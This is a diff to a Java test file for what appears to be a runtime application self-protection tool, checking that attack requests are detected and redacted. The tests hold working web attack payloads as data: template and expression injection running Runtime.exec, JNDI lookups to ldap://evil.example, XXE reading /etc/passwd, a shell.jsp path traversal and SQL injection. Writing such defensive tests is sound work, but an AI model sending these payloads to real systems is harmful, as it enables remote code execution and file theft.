@@ -104,7 +104,8 @@ final class DecisionInputParityTest {
         () -> assertWithheld("request_template_parameter", "Execute", get("/api/render")
             .with("templateBody", "<#assign ex=\"freemarker.template.utility.Execute\"?new()> ${ex(\"id\")}")),
         () -> assertWithheld("request_template_source", "attacker", get("/rest/tinymce/1/macro/preview")
-            .with("template", "https://attacker.example/poc.vm").with("bundle", "attacker")),
+            .with("template", "https://attacker.example/poc.vm").with("bundle", "attacker")
+            .with("macro", "{\"_template\":\"../attacker.vm\"}")),
         () -> assertWithheld("request_expression_header", "Runtime",
             get("/functionRouter").header("spring.cloud.function.routing-expression", EXEC)),
         () -> assertWithheld("request_expression_parameter", "Runtime", get("/index.action")
@@ -115,6 +116,9 @@ final class DecisionInputParityTest {
         () -> assertWithheld("request_expression_path", "Runtime",
             get("/%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%7D/")),
         () -> assertWithheld("request_jndi_lookup", "evil", get("/app/ping").with("q", JNDI).header("x-api-version", JNDI)),
+        // The rule reads "url]" as "url", and so does what is withheld.
+        () -> assertWithheld("request_jndi_lookup", "evil", get("/h2-console/x")
+            .with("driver", "javax.naming.InitialContext").with("url]", "ldap://evil.example/a")),
         () -> assertWithheld("request_xxe_payload", "passwd", get("/solr/demo/select").with("defType", "xmlparser")
             .with("q", "<?xml version=\"1.0\"?><!DOCTYPE m [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><m>&x;</m>")),
         () -> assertWithheld("request_typed_parameter_deserialization", "aced0005", get("/api/jsonws/invoke")
@@ -136,6 +140,31 @@ final class DecisionInputParityTest {
             .with("top.fileFileName", "../shell.jsp").header("content-type", "multipart/form-data; boundary=x")),
         () -> assertWithheld("request_ogc_filter_sql_injection", "SELECT", get("/geoserver/ows").with("request", "GetFeature")
             .with("CQL_FILTER", "strStartsWith(name,'x'') = true and 1=(SELECT CAST ((SELECT version()) AS integer)) -- ') = true"))));
+  }
+
+  @Test
+  void severalValuesOfAParameterAreToldTheSame() {
+    String named = assertSameRequest("request_debug_process_launch",
+        post("/app/rest/debug/processes").with("exePath", "touch /tmp/x", "", "touch /tmp/y"));
+    assertTrue(named.contains("\"exePath\":\"[redacted]\""), named);
+
+    String read = assertSameRequest("request_jndi_lookup", get("/app/ping").with("q", JNDI, "", "plain", JNDI));
+    assertTrue(read.contains("\"q\":\"[redacted],,plain,[redacted]\""), read);
+  }
+
+  @Test
+  void aRequestThatGoesOnWithARejectedTokenIsToldTheSame() {
+    Request request = get("/de2api/user/info").header("x-de-token", "eyJhbGciOiJIUzI1NiJ9.eyJ1aWQiOjF9.c2lnbmF0dXJl");
+    OhMyRaspHooks.beforeDataEaseFilterContinuation("token rejected", request);
+    String primary = broker.evaluated.getAndSet("");
+    BackportHooks.beforeHttpRequest(request);
+    try {
+      BackportHooks.beforeDataEaseFilterContinuation("token rejected", request);
+    } finally {
+      BackportHooks.afterHttpRequest();
+    }
+    assertTrue(primary.contains("request_jwt_verification_failure"), primary);
+    assertEquals(requestOf(primary), requestOf(broker.evaluated.get()));
   }
 
   @Test
@@ -260,7 +289,7 @@ final class DecisionInputParityTest {
     }
 
     private static String encoded(String text) {
-      return URLEncoder.encode(text, StandardCharsets.UTF_8).replace("+", "%20");
+      return URLEncoder.encode(text, StandardCharsets.UTF_8);
     }
 
     public String getMethod() { return method; }
